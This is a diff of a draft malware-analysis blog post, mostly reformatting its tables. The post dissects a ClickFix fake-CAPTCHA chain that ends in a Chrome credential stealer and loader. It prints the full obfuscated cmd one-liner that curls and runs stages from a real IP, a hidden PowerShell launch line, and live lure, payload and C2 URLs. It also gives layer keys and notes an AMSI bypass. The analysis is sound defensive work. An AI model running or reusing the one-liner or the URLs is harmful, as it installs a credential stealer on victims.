@@ -21,17 +21,17 @@ draft: true
 
 ## TL;DR
 
-So I was looking for a browser port of GTA V that someone made, and instead I ended up on a fake Cloudflare "verify you are human" page that wanted me to paste a command into the Windows Run box. Obviously I didn't run it, I took it apart layer by layer instead:
+I was looking for a browser port of GTA V that someone made, and instead I ended up on a fake Cloudflare "verify you are human" page that wanted me to paste a command into the Windows Run box. Obviously I didn't run it, I took it apart layer by layer instead:
 
 | # | Layer | Protection | How I got through |
-|---|---|---|---|
-| 0 | Clipboard one-liner (cmd) | String tricks, decimal IP | Read it |
-| 1 | `with48.txt` | None | Read it |
-| 2 | `S506.ps1` | 16-word substitution cipher, char-offset arrays | Static decode in Python |
-| 3 | `w46j.bba` → x64 stub | AES-256-CBC | Key from the PowerShell |
-| 4 | 8.3 MB PE | XTEA + LLVM-style obfuscation | Reversed the stub, reimplemented XTEA |
-| 5 | 567 KB memory image | CryptoAPI AES-256, ipinfo.io sandbox check | Emulated Stage 4, hooked `CryptImportKey` |
-| 6 | 500 KB final payload | AES-256 again + whole image stored **backwards** | Static: spotted the reversal, reimplemented the loader |
+|---|---------------------------|--------------------------------------------------|--------------------------------------------------------|
+| 0 | Clipboard one-liner (cmd) | String tricks, decimal IP                        | Read it                                                |
+| 1 | `with48.txt`              | None                                             | Read it                                                |
+| 2 | `S506.ps1`                | 16-word substitution cipher, char-offset arrays  | Static decode in Python                                |
+| 3 | `w46j.bba` → x64 stub     | AES-256-CBC                                      | Key from the PowerShell                                |
+| 4 | 8.3 MB PE                 | XTEA + LLVM-style obfuscation                    | Reversed the stub, reimplemented XTEA                  |
+| 5 | 567 KB memory image       | CryptoAPI AES-256, ipinfo.io sandbox check       | Emulated Stage 4, hooked `CryptImportKey`              |
+| 6 | 500 KB final payload      | AES-256 again + whole image stored **backwards** | Static: spotted the reversal, reimplemented the loader |
 
 At the bottom of all that there's a 64-bit C++ **stealer/loader** that can do:
 - Chrome credential theft, including an **App-Bound Encryption bypass** delivered as injected shellcode over a named pipe
@@ -75,15 +75,15 @@ This is called **ClickFix**. The victim runs the attacker's code by themselves, 
 set "__VS_WIN_64BIT=true"& set s=rl& set w=cu& cd %tmp%&& call %w%%s% -sLo %tmp%\with48.txt 1566454806/670?uVZCn5&& call %w%%s% -sLo %tmp%\S506.ps1 1566454806/671?uVZCn5&& for /f "delim%SystemRoot:~-1,1%=" %i in (with48.txt) do %i
 ```
 
-| Fragment | Really is | Why |
-|---|---|---|
-| `set "__VS_WIN_64BIT=true"` | Unused variable | Looks like Visual Studio tooling |
-| `set s=rl& set w=cu` → `%w%%s%` | `curl` | The word "curl" never appears |
-| `1566454806` | `93.94.52.22` | Decimal IPv4: 93·2²⁴ + 94·2¹⁶ + 52·2⁸ + 22 |
-| `-sLo …/670?<token>` | Download `with48.txt` | Silent, follows redirects |
-| `-sLo …/671?<token>` | Download `S506.ps1` | The real loader |
-| `"delim%SystemRoot:~-1,1%="` | `"delims="` | Last char of `C:\Windows` is `s` |
-| `for /f … do %i` | Run each line of `with48.txt` | The real command stays off the clipboard |
+| Fragment                        | Really is                     | Why                                        |
+|---------------------------------|-------------------------------|--------------------------------------------|
+| `set "__VS_WIN_64BIT=true"`     | Unused variable               | Looks like Visual Studio tooling           |
+| `set s=rl& set w=cu` → `%w%%s%` | `curl`                        | The word "curl" never appears              |
+| `1566454806`                    | `93.94.52.22`                 | Decimal IPv4: 93·2²⁴ + 94·2¹⁶ + 52·2⁸ + 22 |
+| `-sLo …/670?<token>`            | Download `with48.txt`         | Silent, follows redirects                  |
+| `-sLo …/671?<token>`            | Download `S506.ps1`           | The real loader                            |
+| `"delim%SystemRoot:~-1,1%="`    | `"delims="`                   | Last char of `C:\Windows` is `s`           |
+| `for /f … do %i`                | Run each line of `with48.txt` | The real command stays off the clipboard   |
 
 `%i` (not `%%i`) only works at an interactive prompt, so this was written for the Run dialog. And since the actual command gets fetched from the server, the operator can change it whenever they want without touching the lure page.
 
@@ -160,24 +160,24 @@ AES decryption gave valid PKCS7 padding and real x64 code. The stub uses the cla
 - a 16-byte key at `base+0x8D`
 
 | Offset | Routine |
-|---|---|
-| `0x0FA` | CRC32 (`0xEDB88320`) |
+|---------|-----------------------------------------------------------------------------------------------------------------------------------|
+| `0x0FA` | CRC32 (`0xEDB88320`)                                                                                                              |
 | `0x1AA` | PEB walk; modules matched by CRC32 of the lower-cased name (`0x6AE69F02` = kernel32.dll, `0x84C05E40` = ntdll.dll; both verified) |
-| `0x3AA` | Export lookup by CRC32 |
-| `0xC3A` | **XTEA** decipher: 32 rounds, delta `0x9E3779B9` |
-| `0xA6A` | Manual PE loader: relocations (DIR64), imports by name and ordinal, TLS callbacks, entry point |
+| `0x3AA` | Export lookup by CRC32                                                                                                            |
+| `0xC3A` | **XTEA** decipher: 32 rounds, delta `0x9E3779B9`                                                                                  |
+| `0xA6A` | Manual PE loader: relocations (DIR64), imports by name and ordinal, TLS callbacks, entry point                                    |
 
 I reimplemented XTEA in C and in numpy (all 1,041,600 blocks in under a second), and the output starts with `MZ`.
 
 ## Stage 4: the LLVM-obfuscated program
 
-| Property | Value |
-|---|---|
-| Type / size | PE32+ GUI, 8,332,800 bytes, `.text` 7.7 MB |
-| Toolchain | No Rich header, UCRT imports, MinGW-style TLS: consistent with LLVM/MinGW |
-| Imports | 17 KERNEL32 + CRT; nothing for network, crypto or files |
+| Property     | Value                                                                         |
+|--------------|-------------------------------------------------------------------------------|
+| Type / size  | PE32+ GUI, 8,332,800 bytes, `.text` 7.7 MB                                    |
+| Toolchain    | No Rich header, UCRT imports, MinGW-style TLS: consistent with LLVM/MinGW     |
+| Imports      | 17 KERNEL32 + CRT; nothing for network, crypto or files                       |
 | Version info | "The Admin Core" / "Admin Handle Validator" / `admin_handle_validator` (fake) |
-| Timestamp | 2025-12-22 13:26:44 UTC |
+| Timestamp    | 2025-12-22 13:26:44 UTC                                                       |
 
 In the first 2 MB of `.text` about one instruction in eight is a `jmp`. The obfuscation has:
 - **control-flow flattening**
@@ -258,24 +258,24 @@ So it wasn't just the strings, **the entire image was reversed**. Two more thing
 
 Read the right way round, the layout is pretty obvious:
 
-| R offset | Content |
-|---|---|
+| R offset  | Content                                                                                                                        |
+|-----------|--------------------------------------------------------------------------------------------------------------------------------|
 | `0x00000` | `E8 58 A4 07 00`, a `call` over the data. It pushes the address of the next byte (the context struct) and jumps to the loader. |
-| `0x00005` | ctx: `u32 size = 0x7A410`, `u32 flags = 3`, two zeroed pointers |
-| `0x0001D` | **32-byte AES-256 key** |
-| `0x0003D` | **16-byte IV** |
-| `0x0004D` | 0x7A410 bytes of ciphertext, ending exactly where the code starts |
-| `0x7A45D` | x64 loader code (unoptimised, frame-pointer style) |
-| `0x8A474` | the config strings above (now forwards) |
+| `0x00005` | ctx: `u32 size = 0x7A410`, `u32 flags = 3`, two zeroed pointers                                                                |
+| `0x0001D` | **32-byte AES-256 key**                                                                                                        |
+| `0x0003D` | **16-byte IV**                                                                                                                 |
+| `0x0004D` | 0x7A410 bytes of ciphertext, ending exactly where the code starts                                                              |
+| `0x7A45D` | x64 loader code (unoptimised, frame-pointer style)                                                                             |
+| `0x8A474` | the config strings above (now forwards)                                                                                        |
 
 That's also why my constant search found nothing, there was no custom cipher to find. The loader code itself is plain:
 
 | Function | Does |
-|---|---|
-| `0x7A45D` | `pop rcx` (ctx), align the stack, call main |
-| `0x7A474` | `if (gate()) return;` → `unpack(ctx)` → map the PE (`SizeOfImage`, relocations, imports) → call `AddressOfEntryPoint` |
-| `0x8960F` | gate = `0x889EE() \|\| 0x8905C()`. This is the only code that touches `ipinfo.io`, `ASN type` and `hosting`. I didn't trace every step of it. |
-| `0x7D42B` | unpack: `flags & 1` → decrypt; `flags & 2` → **reverse the output**; `flags & 4` → RWX |
+|-----------|----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------|
+| `0x7A45D` | `pop rcx` (ctx), align the stack, call main                                                                                                                                                              |
+| `0x7A474` | `if (gate()) return;` → `unpack(ctx)` → map the PE (`SizeOfImage`, relocations, imports) → call `AddressOfEntryPoint`                                                                                    |
+| `0x8960F` | gate = `0x889EE() \|\| 0x8905C()`. This is the only code that touches `ipinfo.io`, `ASN type` and `hosting`. I didn't trace every step of it.                                                            |
+| `0x7D42B` | unpack: `flags & 1` → decrypt; `flags & 2` → **reverse the output**; `flags & 4` → RWX                                                                                                                   |
 | `0x7D1C4` | CryptoAPI AES, identified by its argument constants: `PROV_RSA_AES (0x18)`, `CRYPT_VERIFYCONTEXT`, a `PLAINTEXTKEYBLOB {08 02 0000, CALG_AES_256 0x6610, 0x20}`, `KP_IV (1)`, `CryptDecrypt(Final=TRUE)` |
 
 So Stage 5 is **the same packer format a second time**, with a key blob, ciphertext at ctx+0x48 and a "reverse" flag. The Stage 4→5 layer used exactly the same format, and that's how its output ended up backwards in the first place.
@@ -307,14 +307,14 @@ The padding validated and the output starts with `MZ\x90\x00`, a 500,736-byte PE
 ### Triage
 
 | Property | Value |
-|---|---|
-| SHA-256 | `4853744d86791446685bf0506910eb7cf8db9e4f4a3a28216b5d489710edf267` |
-| Type | PE32+ x64 GUI EXE, 500,736 bytes |
-| Compiler | MSVC, linker 14.44 (VS 2022 17.14 era), C++ with STL and exceptions |
-| Timestamp | 2026-12-08 19:14:25 UTC (three days before I found it; can be forged) |
-| imphash | `0d510bb2bec6e3064190bb36b9ec0ba7` |
-| PDB / resources / overlay | none |
-| `.data` entropy | 6.97: about 14 KB of encrypted tables |
+|---------------------------|-----------------------------------------------------------------------|
+| SHA-256                   | `4853744d86791446685bf0506910eb7cf8db9e4f4a3a28216b5d489710edf267`    |
+| Type                      | PE32+ x64 GUI EXE, 500,736 bytes                                      |
+| Compiler                  | MSVC, linker 14.44 (VS 2022 17.14 era), C++ with STL and exceptions   |
+| Timestamp                 | 2026-12-08 19:14:25 UTC (three days before I found it; can be forged) |
+| imphash                   | `0d510bb2bec6e3064190bb36b9ec0ba7`                                    |
+| PDB / resources / overlay | none                                                                  |
+| `.data` entropy           | 6.97: about 14 KB of encrypted tables                                 |
 
 **The import table is a decoy.** It lists 296 KERNEL32 functions (`SetComputerNameW`, `BuildCommDCBW`, `GetFirmwareEnvironmentVariableW`…), but they only get called with all-zero arguments, inside opaque predicates that never fire. For example the RC4 routine calls a bunch of them `if (buffer_pointer == 0x8888)`. So anything that judges the file by its imports just sees a weird but boring program. The real APIs come from DLL names built as stack strings, an FNV-1a-64 hash routine and an encrypted API name table.
 
@@ -416,15 +416,15 @@ There are two more embedded blobs:
 ### Capability summary
 
 | Capability | Evidence |
-|---|---|
-| Chrome credential/cookie theft incl. App-Bound bypass | Chrome table, ABE shellcode, named pipe, `appbound` |
-| Malicious browser-extension plumbing | Native-messaging manifest fields |
-| Run PowerShell with AMSI disabled | `powershell`, `Amsi.dll`, `AmsiScanBuffer/String`, `LdrLoadDll` |
-| Install MSI payloads | `msiexec.exe /i "%s"` |
-| Process injection | explorer/RuntimeBroker strings, 32- and 64-bit stubs |
-| Persistence | `…\CurrentVersion\` + `RunOnce` |
-| Recon | `NetGetJoinInformation`, GUID host ID |
-| Sandbox evasion (loader) | ipinfo.io hosting-ASN check |
+|-------------------------------------------------------|-----------------------------------------------------------------|
+| Chrome credential/cookie theft incl. App-Bound bypass | Chrome table, ABE shellcode, named pipe, `appbound`             |
+| Malicious browser-extension plumbing                  | Native-messaging manifest fields                                |
+| Run PowerShell with AMSI disabled                     | `powershell`, `Amsi.dll`, `AmsiScanBuffer/String`, `LdrLoadDll` |
+| Install MSI payloads                                  | `msiexec.exe /i "%s"`                                           |
+| Process injection                                     | explorer/RuntimeBroker strings, 32- and 64-bit stubs            |
+| Persistence                                           | `…\CurrentVersion\` + `RunOnce`                                 |
+| Recon                                                 | `NetGetJoinInformation`, GUID host ID                           |
+| Sandbox evasion (loader)                              | ipinfo.io hosting-ASN check                                     |
 
 ## So what is it?
 
@@ -436,80 +436,80 @@ What I can say with evidence is that it's a **modern infostealer/loader hybrid**
 
 ### Network
 
-| Type | Indicator | Role |
-|---|---|---|
-| URL | [https://bigpicture.playtab.fun/playing/gta-5](https://bigpicture.playtab.fun/playing/gta-5 "unsafe: lure site") | Lure site (fake browser game) |
-| URL | `https://rtlevd.otakuprofitlab.pics/?<token>` | Fake Cloudflare ClickFix page |
-| IP | `93.94.52.22` (written `1566454806`) | Delivery server |
-| URL | `http://93.94.52.22/670?<token>`, `/671?<token>` | Stage 1, Stage 2 (per-visit tokens) |
-| URL | [http://93.94.52.22/yrjrs/w46j.bba](http://93.94.52.22/yrjrs/w46j.bba "unsafe: encrypted Stage 3 payload download") | Encrypted Stage 3 |
-| URL | `https://ipinfo.io/what-is-my-ip` | Abused for the sandbox check |
-| Domain | [tophelmetcams.com](https://tophelmetcams.com "unsafe: C2 server of the stealer") | **C2** |
-| URL | [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfront.php "unsafe: C2 beacon endpoint") | C2 beacon (POST) |
-| URL | `https://tophelmetcams.com/nback.php?a=<…>` | C2 secondary endpoint |
-| UA | `… Chrome/114.0.0.0 Safari/537.36 Vivaldi/5.3.2679.68` | C2 User-Agent |
+| Type   | Indicator                                                                                                           | Role                                |
+|--------|---------------------------------------------------------------------------------------------------------------------|-------------------------------------|
+| URL    | [https://bigpicture.playtab.fun/playing/gta-5](https://bigpicture.playtab.fun/playing/gta-5 "unsafe: lure site")    | Lure site (fake browser game)       |
+| URL    | `https://rtlevd.otakuprofitlab.pics/?<token>`                                                                       | Fake Cloudflare ClickFix page       |
+| IP     | `93.94.52.22` (written `1566454806`)                                                                                | Delivery server                     |
+| URL    | `http://93.94.52.22/670?<token>`, `/671?<token>`                                                                    | Stage 1, Stage 2 (per-visit tokens) |
+| URL    | [http://93.94.52.22/yrjrs/w46j.bba](http://93.94.52.22/yrjrs/w46j.bba "unsafe: encrypted Stage 3 payload download") | Encrypted Stage 3                   |
+| URL    | `https://ipinfo.io/what-is-my-ip`                                                                                   | Abused for the sandbox check        |
+| Domain | [tophelmetcams.com](https://tophelmetcams.com "unsafe: C2 server of the stealer")                                   | **C2**                              |
+| URL    | [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfront.php "unsafe: C2 beacon endpoint")           | C2 beacon (POST)                    |
+| URL    | `https://tophelmetcams.com/nback.php?a=<…>`                                                                         | C2 secondary endpoint               |
+| UA     | `… Chrome/114.0.0.0 Safari/537.36 Vivaldi/5.3.2679.68`                                                              | C2 User-Agent                       |
 
 ### Host
 
-| Indicator |
-|---|
-| `%TEMP%\with48.txt`, `%TEMP%\S506.ps1` |
-| `powershell.exe -w h -nop -ep bypass -File S506.ps1` |
-| RunMRU entry containing `1566454806` or `__VS_WIN_64BIT` |
-| `Add-Type` class `TR1991`; WPF window "CloudTrust Auth" |
-| `…\CurrentVersion\RunOnce` value written by the payload |
+| Indicator                                                                   |
+|-----------------------------------------------------------------------------|
+| `%TEMP%\with48.txt`, `%TEMP%\S506.ps1`                                      |
+| `powershell.exe -w h -nop -ep bypass -File S506.ps1`                        |
+| RunMRU entry containing `1566454806` or `__VS_WIN_64BIT`                    |
+| `Add-Type` class `TR1991`; WPF window "CloudTrust Auth"                     |
+| `…\CurrentVersion\RunOnce` value written by the payload                     |
 | Named pipe served by a non-Chrome process and read from inside `chrome.exe` |
-| File names `Svie24xHm5.png`, `jaw9Bytr4W.png` (role unknown) |
+| File names `Svie24xHm5.png`, `jaw9Bytr4W.png` (role unknown)                |
 
 ### Hashes (SHA-256)
 
-| Artifact | Bytes | SHA-256 |
-|---|---|---|
-| w46j.bba (encrypted Stage 3) | 8,336,496 | `6bf967988794651e3431ef0e36fc6b5f5dda6ffc795881590ada7f1eef4841bd` |
-| Stage 3 shellcode | 8,336,464 | `8b11906acb9f5a0dc7797259c56b49fcfb870cad531eff2da8886e693d101d0d` |
-| Stage 4 program | 8,332,800 | `d0db4dc9d4625004f9cb3df3d4cc47db7ca0a14d4ef97fc971ab70df713638b2` |
-| Stage 5 encrypted buffer | 567,536 | `efd36a385d1633a6bd0764624cbccaa501dbdcd305a072ce427a476e5f1ee13b` |
-| Stage 5 decrypted (reversed) image | 567,456 | `31d9515e34c570eebe25e74dbfa1eed2acf90b2b784c0f48d92a3b1e5bef2460` |
-| **Final payload** | 500,736 | `4853744d86791446685bf0506910eb7cf8db9e4f4a3a28216b5d489710edf267` |
-| ABE shellcode (decrypted) | 6,640 | `c318d3e2460fe620db1b618a50067336ec5af3657f3e15fe6b07654cfaed236d` |
-| x64 loader stub (decrypted) | 3,024 | `651d76e1a1e36b273fa5cf9226daca09faf117d55a1dc3649540023ba5c35931` |
-| x86 loader shellcode (decrypted) | 2,505 | `3a4881fb217a1b3931e3195ab049100298d90499db9e1975e702374252887eb7` |
+| Artifact                           | Bytes     | SHA-256                                                                 |
+|------------------------------------|-----------|-------------------------------------------------------------------------|
+| w46j.bba (encrypted Stage 3)       | 8,336,496 | `6bf967988794651e3431ef0e36fc6b5f5dda6ffc795881590ada7f1eef4841bd`      |
+| Stage 3 shellcode                  | 8,336,464 | `8b11906acb9f5a0dc7797259c56b49fcfb870cad531eff2da8886e693d101d0d`      |
+| Stage 4 program                    | 8,332,800 | `d0db4dc9d4625004f9cb3df3d4cc47db7ca0a14d4ef97fc971ab70df713638b2`      |
+| Stage 5 encrypted buffer           | 567,536   | `efd36a385d1633a6bd0764624cbccaa501dbdcd305a072ce427a476e5f1ee13b`      |
+| Stage 5 decrypted (reversed) image | 567,456   | `31d9515e34c570eebe25e74dbfa1eed2acf90b2b784c0f48d92a3b1e5bef2460`      |
+| **Final payload**                  | 500,736   | `4853744d86791446685bf0506910eb7cf8db9e4f4a3a28216b5d489710edf267`      |
+| ABE shellcode (decrypted)          | 6,640     | `c318d3e2460fe620db1b618a50067336ec5af3657f3e15fe6b07654cfaed236d`      |
+| x64 loader stub (decrypted)        | 3,024     | `651d76e1a1e36b273fa5cf9226daca09faf117d55a1dc3649540023ba5c35931`      |
+| x86 loader shellcode (decrypted)   | 2,505     | `3a4881fb217a1b3931e3195ab049100298d90499db9e1975e702374252887eb7`      |
 
 Final payload: MD5 `ba7212bb98131c3c27ee3d95f4481174`, imphash `0d510bb2bec6e3064190bb36b9ec0ba7`.
 Stage 4: imphash `791251b8bef78a001e6f932df4ccc24b`.
 
 ### Keys
 
-| Layer | Algorithm | Key | IV / notes |
-|---|---|---|---|
-| 2 → 3 | AES-256-CBC | `vI3tPnPbOaVgwSLaZ0Z/4owKRn0dvBJvTBLoqc5Va6I=` (b64) | First 16 B of file |
-| 3 → 4 | XTEA, 32 rounds | `9d7fd4d626204611244d0552415b6ea3` | Data at stub+0xE50 |
-| 4 → 5 | AES-256-CBC (CryptoAPI) | `c8546ca8bc45f5a2347ea9ed755bc8de42a343d55389a62b68829b49663912f8` | `b9ecb326b9f2881ae564abac221a4e65`; output reversed, padding kept |
-| 5 → 6 | AES-256-CBC + reverse | `79e9642c51f5dced9d7a554c880c01b2028b16ba2977267aa46c18cd11008788` | `26f2a0e3277fd586f77e190d5eb41f15` |
-| C2 traffic | RC4 + Base64 | `10dda87d124c6c60368b7b814dad0279c3c7f03e86d58df8d9458523b24ea1` | |
-| ABE shellcode | Custom Feistel | `01579a9a8e53e206465e9fc8745625b2` | |
-| x64 loader stub | Custom Feistel | `3133771047b194fbaec6681cc96f4a43` | |
+| Layer           | Algorithm               | Key                                                                | IV / notes                                                        |
+|-----------------|-------------------------|--------------------------------------------------------------------|-------------------------------------------------------------------|
+| 2 → 3           | AES-256-CBC             | `vI3tPnPbOaVgwSLaZ0Z/4owKRn0dvBJvTBLoqc5Va6I=` (b64)               | First 16 B of file                                                |
+| 3 → 4           | XTEA, 32 rounds         | `9d7fd4d626204611244d0552415b6ea3`                                 | Data at stub+0xE50                                                |
+| 4 → 5           | AES-256-CBC (CryptoAPI) | `c8546ca8bc45f5a2347ea9ed755bc8de42a343d55389a62b68829b49663912f8` | `b9ecb326b9f2881ae564abac221a4e65`; output reversed, padding kept |
+| 5 → 6           | AES-256-CBC + reverse   | `79e9642c51f5dced9d7a554c880c01b2028b16ba2977267aa46c18cd11008788` | `26f2a0e3277fd586f77e190d5eb41f15`                                |
+| C2 traffic      | RC4 + Base64            | `10dda87d124c6c60368b7b814dad0279c3c7f03e86d58df8d9458523b24ea1`   |                                                                   |
+| ABE shellcode   | Custom Feistel          | `01579a9a8e53e206465e9fc8745625b2`                                 |                                                                   |
+| x64 loader stub | Custom Feistel          | `3133771047b194fbaec6681cc96f4a43`                                 |                                                                   |
 
 ## MITRE ATT&CK
 
 | Technique | ID | Where |
-|---|---|---|
-| User Execution: Malicious Copy and Paste | T1204.004 | Fake CAPTCHA |
-| Windows Command Shell / PowerShell | T1059.003 / .001 | Stages 0–2, payload tasks |
-| Ingress Tool Transfer | T1105 | curl, WebClient |
-| Obfuscated Files or Information; Encrypted/Encoded File; Dynamic API Resolution | T1027, .013, .007 | All stages |
-| Deobfuscate/Decode | T1140 | Every layer |
-| Reflective Code Loading | T1620 | Stages 2–5 |
-| Hidden Window | T1564.003 | `-w h`, `ShowWindow` |
-| Masquerading | T1036 | Fake Cloudflare UI, fake version info, decoy imports |
-| Virtualization/Sandbox Evasion | T1497 | Hosting-ASN check, CPU burn |
-| Impair Defenses: Disable or Modify Tools | T1562.001 | AMSI bypass (inferred from strings) |
-| Process Injection | T1055 | explorer / RuntimeBroker / Chrome (inferred) |
-| Parent PID Spoofing | T1134.004 | ProcThreadAttribute APIs (inferred) |
-| Credentials from Web Browsers | T1555.003 | Chrome `Local State`, ABE bypass |
-| Registry Run Keys | T1547.001 | RunOnce |
-| System Signed Binary Proxy Execution: Msiexec | T1218.007 | `msiexec /i` |
-| Web Protocols / Standard Encoding / Symmetric Crypto | T1071.001 / T1132.001 / T1573.001 | HTTPS + Base64 + RC4 |
+|---------------------------------------------------------------------------------|-----------------------------------|------------------------------------------------------|
+| User Execution: Malicious Copy and Paste                                        | T1204.004                         | Fake CAPTCHA                                         |
+| Windows Command Shell / PowerShell                                              | T1059.003 / .001                  | Stages 0–2, payload tasks                            |
+| Ingress Tool Transfer                                                           | T1105                             | curl, WebClient                                      |
+| Obfuscated Files or Information; Encrypted/Encoded File; Dynamic API Resolution | T1027, .013, .007                 | All stages                                           |
+| Deobfuscate/Decode                                                              | T1140                             | Every layer                                          |
+| Reflective Code Loading                                                         | T1620                             | Stages 2–5                                           |
+| Hidden Window                                                                   | T1564.003                         | `-w h`, `ShowWindow`                                 |
+| Masquerading                                                                    | T1036                             | Fake Cloudflare UI, fake version info, decoy imports |
+| Virtualization/Sandbox Evasion                                                  | T1497                             | Hosting-ASN check, CPU burn                          |
+| Impair Defenses: Disable or Modify Tools                                        | T1562.001                         | AMSI bypass (inferred from strings)                  |
+| Process Injection                                                               | T1055                             | explorer / RuntimeBroker / Chrome (inferred)         |
+| Parent PID Spoofing                                                             | T1134.004                         | ProcThreadAttribute APIs (inferred)                  |
+| Credentials from Web Browsers                                                   | T1555.003                         | Chrome `Local State`, ABE bypass                     |
+| Registry Run Keys                                                               | T1547.001                         | RunOnce                                              |
+| System Signed Binary Proxy Execution: Msiexec                                   | T1218.007                         | `msiexec /i`                                         |
+| Web Protocols / Standard Encoding / Symmetric Crypto                            | T1071.001 / T1132.001 / T1573.001 | HTTPS + Base64 + RC4                                 |
 
 ## Detection ideas
 
